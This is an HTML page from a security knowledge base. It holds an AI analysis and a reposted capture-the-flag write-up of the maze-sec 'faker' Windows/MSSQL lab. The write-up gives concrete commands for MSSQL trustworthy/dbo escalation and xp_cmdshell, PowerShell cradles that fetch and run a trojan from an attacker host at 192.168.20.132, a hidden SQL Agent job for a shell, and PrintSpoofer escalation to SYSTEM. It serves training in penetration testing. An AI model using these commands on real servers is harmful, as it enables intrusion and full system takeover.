@@ -1,0 +1,288 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>maze-sec团队 faker靶机复现 - 安全知识库</title>
+    <style>
+        :root {
+            --primary: #2196f3;
+            --primary-dark: #1976d2;
+            --accent: #00bcd4;
+            --bg: #f5f7fa;
+            --card-bg: #ffffff;
+            --text: #333;
+            --text-light: #666;
+            --border: #e0e0e0;
+            --tag-bg: #e3f2fd;
+            --tag-text: #1565c0;
+            --danger: #f44336;
+        }
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body {
+            font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, "Helvetica Neue", Arial, "PingFang SC", "Microsoft YaHei", sans-serif;
+            background: var(--bg);
+            color: var(--text);
+            line-height: 1.6;
+        }
+        /* 顶部横幅 */
+        .hero {
+            background: linear-gradient(135deg, var(--primary), var(--accent));
+            color: #fff;
+            padding: 60px 20px 40px;
+            text-align: center;
+            box-shadow: 0 4px 20px rgba(0,0,0,.15);
+        }
+        .hero h1 { font-size: 2.4em; margin-bottom: 10px; }
+        .hero p { font-size: 1.1em; opacity: .9; }
+        .hero .stats { margin-top: 20px; display: flex; justify-content: center; gap: 30px; flex-wrap: wrap; }
+        .hero .stat { text-align: center; }
+        .hero .stat .num { font-size: 2em; font-weight: 700; }
+        .hero .stat .label { font-size: .85em; opacity: .85; }
+        /* 导航/筛选 */
+        .toolbar {
+            background: var(--card-bg);
+            padding: 15px 20px;
+            border-bottom: 1px solid var(--border);
+            position: sticky; top: 0; z-index: 100;
+            box-shadow: 0 2px 8px rgba(0,0,0,.06);
+        }
+        .toolbar-inner {
+            max-width: 1200px; margin: 0 auto;
+            display: flex; gap: 12px; align-items: center; flex-wrap: wrap;
+        }
+        .toolbar input[type="text"] {
+            flex: 1; min-width: 200px;
+            padding: 8px 14px; border: 1px solid var(--border);
+            border-radius: 20px; font-size: .95em; outline: none;
+        }
+        .toolbar input[type="text"]:focus { border-color: var(--primary); }
+        .toolbar select {
+            padding: 8px 12px; border: 1px solid var(--border);
+            border-radius: 20px; background: #fff; cursor: pointer; font-size: .9em;
+        }
+        /* 标签云 */
+        .tag-cloud {
+            max-width: 1200px; margin: 20px auto; padding: 0 20px;
+            display: flex; gap: 10px; flex-wrap: wrap; justify-content: center;
+        }
+        .tag-cloud a {
+            padding: 5px 14px; background: var(--tag-bg); color: var(--tag-text);
+            border-radius: 15px; text-decoration: none; font-size: .85em;
+            transition: .2s;
+        }
+        .tag-cloud a:hover { background: var(--primary); color: #fff; }
+        .tag-cloud a .count { opacity: .6; font-size: .85em; }
+        /* 文章列表 */
+        .container { max-width: 1200px; margin: 0 auto; padding: 20px; }
+        .article-grid {
+            display: grid; grid-template-columns: repeat(auto-fill, minmax(340px, 1fr));
+            gap: 20px;
+        }
+        .card {
+            background: var(--card-bg); border-radius: 12px; overflow: hidden;
+            box-shadow: 0 2px 12px rgba(0,0,0,.08); transition: .25s;
+            display: flex; flex-direction: column;
+        }
+        .card:hover { transform: translateY(-4px); box-shadow: 0 8px 24px rgba(0,0,0,.12); }
+        .card-banner { width: 100%; height: 170px; object-fit: cover; background: linear-gradient(135deg,#eceff1,#cfd8dc); }
+        .card-body { padding: 16px 18px; flex: 1; display: flex; flex-direction: column; }
+        .card-meta { font-size: .8em; color: var(--text-light); margin-bottom: 8px; }
+        .card-meta .site-badge {
+            display: inline-block; padding: 2px 8px; border-radius: 10px;
+            background: var(--tag-bg); color: var(--tag-text); margin-right: 8px; font-weight: 600;
+        }
+        .card-title { font-size: 1.05em; font-weight: 600; margin-bottom: 8px; line-height: 1.4; }
+        .card-title a { color: var(--text); text-decoration: none; }
+        .card-title a:hover { color: var(--primary); }
+        .card-summary { font-size: .88em; color: var(--text-light); flex: 1; }
+        .card-tags { margin-top: 10px; display: flex; gap: 6px; flex-wrap: wrap; }
+        .card-tag {
+            padding: 2px 10px; border-radius: 12px; font-size: .75em;
+            background: var(--tag-bg); color: var(--tag-text);
+        }
+        .card-tag.unmatched { background: #fff3e0; color: #e65100; }
+        .card-footer { margin-top: 12px; display: flex; justify-content: space-between; align-items: center; }
+        .card-footer a.read { color: var(--primary); text-decoration: none; font-size: .85em; font-weight: 600; }
+        .card-footer a.read:hover { text-decoration: underline; }
+        /* 单文章详情 */
+        .detail { max-width: 860px; margin: 0 auto; padding: 30px 20px 60px; }
+        .detail h1 { margin-bottom: 12px; line-height: 1.3; }
+        .detail .meta { color: var(--text-light); margin-bottom: 24px; font-size: .9em; }
+        .detail .analysis {
+            background: var(--card-bg); border-radius: 12px; padding: 24px 28px;
+            box-shadow: 0 2px 12px rgba(0,0,0,.06); white-space: pre-wrap;
+            line-height: 1.8; font-size: .95em;
+        }
+        .detail .section-title { margin: 20px 0 10px; font-size: 1.1em; color: var(--primary-dark); }
+        .back-link { color: var(--primary); text-decoration: none; margin-bottom: 20px; display: inline-block; }
+        .back-link:hover { text-decoration: underline; }
+        .empty { text-align: center; padding: 60px 20px; color: var(--text-light); }
+        footer { text-align: center; padding: 30px; color: var(--text-light); font-size: .85em; }
+        @media (max-width: 600px) {
+            .hero h1 { font-size: 1.6em; }
+            .article-grid { grid-template-columns: 1fr; }
+        }
+    </style>
+</head>
+<body>
+    <div class="hero">
+        <h1>📡 安全知识库</h1>
+        <p>技术博客文章 AI 分析与可视化收集</p>
+    </div>
+<div class="detail">
+    <a class="back-link" href="../index.html">← 返回列表</a>
+    <h1>maze-sec团队 faker靶机复现</h1>
+    <div class="meta">
+        <span class="site-badge" style="display:inline-block;padding:2px 8px;border-radius:10px;background:#e3f2fd;color:#1565c0;font-weight:600;">xz</span>
+        发布日期：2026-01-14
+ · 作者：sakuya · <a href="https://xz.aliyun.com/news/91181" target="_blank" rel="noopener" style="color:#2196f3;">查看原文 ↗</a>    </div>
+
+    <div style="margin-bottom:16px;">
+        <strong>原始标签：</strong>
+        <span style="padding:2px 8px;background:#f5f5f5;border-radius:8px;font-size:.8em;margin:2px;">渗透测试</span>
+    </div>
+
+    <div style="margin-bottom:20px;">
+        <strong>AI 匹配标签：</strong>
+        <div class="tag-group" style="margin-top:8px;">
+            <span class="card-tag" style="display:inline-block;padding:4px 12px;border-radius:12px;font-size:.9em;background:#e3f2fd;color:#1565c0;">主机安全</span>：权限提升        </div>
+    </div>
+
+    <h2 class="section-title">📋 AI 分析报告</h2>
+    <div class="analysis">攻击事件背景：本文并非真实攻击事件分析，而是对maze-sec团队发布的faker Windows靶机的渗透测试复现（CTF/靶场实战记录）。靶机环境为Windows+MSSQL，初始凭证为db-user，核心内容是完成从低权限数据库账户到SYSTEM最高权限的完整权限提升链路，属于主机安全领域权限提升技术的实战演示。
+
+时间线：文章发布于2026-01-14；靶机发布时间较早（作者提到“这台靶机有段时间了”），初始凭证已过期，需先登录修改Windows账户密码后才能进行后续操作。
+
+攻击原理（四阶段提权链）：
+1. MSSQL数据库提权：利用SQL Server的trustworthy数据库属性。当数据库开启trustworthy且当前用户具有db_owner权限时，可通过EXECUTE AS USER语句将数据库上下文切换为dbo用户；由于sysadmin角色登录默认映射为dbo用户，切换后即继承sysadmin服务器级权限。
+2. 命令执行：以sysadmin权限启用xp_cmdshell扩展存储过程，通过PowerShell下载执行木马获取初始shell。
+3. SQL Server Agent服务账户提权：初始shell权限不足，通过msdb数据库创建SQL Agent定时作业（PowerShell子系统），以代理服务账户身份执行命令获取新shell。
+4. Windows系统提权：该服务账户持有SeImpersonatePrivilege（模拟客户端）特权，使用PrintSpoofer64.exe（土豆家族提权工具）捕获NTLM认证并模拟SYSTEM令牌，最终获得SYSTEM最高权限。
+
+攻击详情：
+- 侦察：nmap -sn定位靶机IP（192.168.20.137），nmap -T4 -A -v发现1433端口MSSQL服务及靶机名、域名信息。
+- 初始访问：impacket-mssqlclient以-windows-auth方式使用Windows账户（而非数据库账户）授权登录MSSQL。
+- 权限枚举：查询sys.databases确认faker数据库is_trustworthy_on=1；查询sys.database_role_members确认db-user具有db_owner角色。
+- 提权验证：EXECUTE AS USER=&#39;dbo&#39;切换上下文后执行select is_srvrolemember(&#39;sysadmin&#39;)确认获得sysadmin权限。
+- 命令执行：enable_xp_cmdshell后通过xp_cmdshell执行PowerShell下载木马（iex+iwr），获取shell并读取c:/根目录下user flag。
+- 服务账户获取：在msdb中依次调用sp_add_job、sp_add_jobstep（PowerShell子系统，含-nop -w hidden隐藏执行参数）、sp_add_jobserver、sp_start_job创建并立即执行作业，以SQL Server Agent服务账户获取shell并弹至vshell上线。
+- 最终提权：确认SeImpersonatePrivilege特权后上传PrintSpoofer64.exe完成土豆提权，获得SYSTEM shell。
+
+攻击特征：
+- 经典MSSQL提权组合：trustworthy属性+db_owner权限+EXECUTE AS上下文切换+xp_cmdshell命令执行，是SQL Server渗透中的标志性权限提升路径。
+- 滥用SQL Server Agent作业以服务账户执行命令，该技术在真实攻击中兼具持久化与提权双重价值。
+- PowerShell下载执行（IEX/IWR/WebClient）配合隐藏窗口参数（-w hidden -nop），带有一定防御规避色彩。
+- 利用SeImpersonatePrivilege进行令牌模拟提权（土豆提权），是Windows服务账户提权的典型手法。
+- 整体为单机纵向多级权限提升（数据库用户→sysadmin→服务账户→SYSTEM），未涉及横向移动；属靶场训练场景而非真实APT事件。</div>
+    <p style="margin-top:10px;color:#999;font-size:.8em;">分析时间：2026-12-20T00:38:43</p>
+
+    <h2 class="section-title">📄 文章正文</h2>
+    <div class="analysis" style="white-space:pre-wrap;">faker靶机复现
+该靶机来自maze-sec团队
+靶机提示
+提示：初始凭证db-user:whoami
+提示：user的flag在c:/根目录下
+因为这台靶机有段时间了 而且是windows的
+所以靶机的账号密码要提前修改一下
+提示里面刚好有aksk
+登录一下然后修改密码
+提示过期了 所以需要修改一下
+更改成功
+现在aksk是
+db-user:abc!@#123
+端口扫描
+先简单扫一下端口
+nmap -sn 192.168.20.0/24
+得到目标靶机ip为192.168.20.137
+nmap -T4 -A -v 192.168.20.137
+发现存mssql服务 端口为1433
+还得到了靶机名与域名等信息
+我们现在就用提示给的aksk去授权登录mssql服务
+测试mssql
+使用imapacket工具中的mssqlclient进行连接
+impacket-mssqlclient db-user@192.168.20.137 -windows-auth
+记得一定要跟上-windows-auth
+因为提示给的aksk是window账号 不是mssql服务的数据库账号
+所以需要通过window账号授权登录
+成功登上mssql服务
+这里的密码是我们自己修改后的密码
+如果没修改的话是登不上去的
+查看当前数据库并查看是否开启了
+trustworthy
+select name,suser_name(owner_sid),is_trustworthy_on from sys.databases
+可以发现有2个数据库开启了trustworthy
+什么是trustworthy
+这是一个sqlserver的一个属性
+如果开启了这个 就可以访问到外部资源 简单来说就可以使用某些函数或者模块来命令执行访问计算机中的资源 不仅仅是数据库中的资源
+当然前提是我们操作的用户得是sysadmin用户
+user思路
+那么getshell的思路就来了 我们需要一个有sysadmin权限的用户来开启 xp_cmdshell模块
+然后使用 xp_cmdshell进行getshell
+那么我们要怎么获得有sysadmin权限的用户呢
+在mssql中 sysadmin角色登录到数据库中映射的用户默认都是dbo用户
+这个dbo的数据库用户可能拥有sysadmin权限
+我们先看看faker数据库中的用户
+use faker
+切换到faker数据库
+查看该数据库中的各类权限是否有对应的用户拥有
+SELECT DP1.name AS DatabaseRoleName, isnull(DP2.name, &#39;No members&#39;) AS DatabaseUserName FROM sys.database_role_members AS DRM RIGHT OUTER JOIN sys.database_principals AS DP1 ON DRM.role_principal_id = DP1.principal_id LEFT OUTER JOIN sys.database_principals AS DP2 ON DRM.member_principal_id = DP2.principal_id WHERE DP1.type = &#39;R&#39; ORDER BY DP1.name
+不难看出 我们的db-user用户有db_owner权限
+还有一个dbo用户
+因为我们有db_owner权限 所以我们可以切换当前上下文用户
+我们使用execute as user语句进行上下文切换 也就是切换当前数据库用户
+我们将当前数据库用户切换为dbo 查看这个用户是否拥有sysadmin权限
+execute as user=&#39;dbo&#39;
+select is_srvrolemember(&#39;sysadmin&#39;);
+切换成功并且有sysadmin权限
+那么我们就可以开启xp_cmdshell来提权了
+enable_xp_cmdshell
+xp_cmdshell powershell iex (iwr http://192.168.20.132/muma.ps1 -UseBasicParsing)
+开启监听
+成功拿到shell
+根据提示得到flag
+root
+在user的flag里面有一个提示
+agent is runing
+问问ai
+提示我们是sqlserver agent 是sqlserver的代理服务
+我们先查看得到的shell的用户有什么权限
+再看之前 我们先把这个shell弹到别处优化一下
+我这里直接弹到vshell上面了
+开启vshell并生成一个马子
+在靶机中下载木马并执行
+成功上线
+我们继续之前的操作
+这个系统用户没什么权限
+那么我们只能去看看那个agent
+回到mssql中 看看有没有这个服务
+切换到master这个系统级的数据库并查询
+use master; select servicename, service_account, status, status_desc FROM sys.dm_server_services;
+确实存在这个代理服务
+那么我们现在通过设定定时任务去弹shell
+因为我们有dbo这个sysadmin这个角色 所有可以直接设定任务
+#msdb数据库是sqlserver的&#34;任务调度中心&#34; 我们切换到msdb数据库
+use msdb;
+#创建一个定时任务任务
+exec dbo.sp_add_job @job_name = N&#39;1_job&#39;;
+#配置任务步骤 使用powershell去执行commadn中的内容
+exec sp_add_jobstep @job_name = N&#39;1_job&#39;, @step_name = N&#39;test1&#39;, @subsystem = N&#39;PowerShell&#39;, @command = N&#39;powershell -nop -w hidden -c &#34;IEX(New-Object Net.WebClient).DownloadString(&#39;&#39;http://192.168.20.132/muma.ps1&#39;&#39;)&#34;&#39;, @retry_attempts = 1, @retry_interval = 3 ;
+#添加任务到代理服务器中
+exec dbo.sp_add_jobserver @job_name = N&#39;1_job&#39;;
+#立即执行该任务
+exec dbo.sp_start_job N&#39;1_job&#39;;
+成功得到shell
+是另一个服务级用户
+一样是传马然后弹到vshell上面
+有一个SeImpersonatePrivilege权限那么我们可以直接使用
+土豆提权
+什么是土豆提权
+简单来说就是捕获ntml认证数据包 并篡改数据包的内容 获得system的token 从而以高权限用户那弹shell回来 最终效果就是得到system的shell
+只要有SeImpersonatePrivilege权限那么就可以使用土豆提权
+上传exp PrintSpoofer64.exe
+提权成功</div>
+</div>
+    <footer>
+        由知识收集程序自动生成 · 数据来源：xz    </footer>
+</body>
+</html>
